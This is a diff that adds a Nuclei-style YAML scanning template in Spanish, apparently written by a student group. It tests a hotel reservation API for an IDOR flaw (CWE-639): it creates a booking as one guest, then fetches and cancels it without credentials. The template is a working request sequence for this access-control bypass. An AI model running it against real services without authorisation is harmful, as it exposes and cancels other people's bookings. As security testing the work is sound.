@@ -1,0 +1,39 @@
+# Plantilla propia: crea una reserva como Ana y la consulta y cancela como un extrano, sin credenciales.
+id: srh-reserva-ajena
+
+info:
+  name: SRH - Acceso a una reserva ajena
+  author: grupo-t3
+  severity: high
+  description: La API permite consultar y cancelar cualquier reserva conociendo solo su id.
+  classification:
+    cwe-id: CWE-639
+  tags: srh,idor
+
+http:
+  - raw:
+      - |
+        POST /api/reservas HTTP/1.1
+        Host: {{Hostname}}
+        Content-Type: application/json
+
+        {"habitacion": 202, "cliente": "Ana Vera", "correo": "ana@correo.ec", "llegada": "2028-05-10", "salida": "2028-05-13", "huespedes": 2}
+      - |
+        GET /api/reservas/{{id}} HTTP/1.1
+        Host: {{Hostname}}
+      - |
+        POST /api/reservas/{{id}}/cancelacion HTTP/1.1
+        Host: {{Hostname}}
+
+    extractors:
+      - type: regex
+        name: id
+        part: body_1
+        group: 1
+        regex: ['"id":(\d+)']
+        internal: true
+
+    matchers:
+      - type: dsl
+        dsl:
+          - 'status_code_1 == 201 && status_code_2 == 200 && contains(body_2, "Ana Vera") && status_code_3 == 200 && contains(body_3, "CANCELADA")'
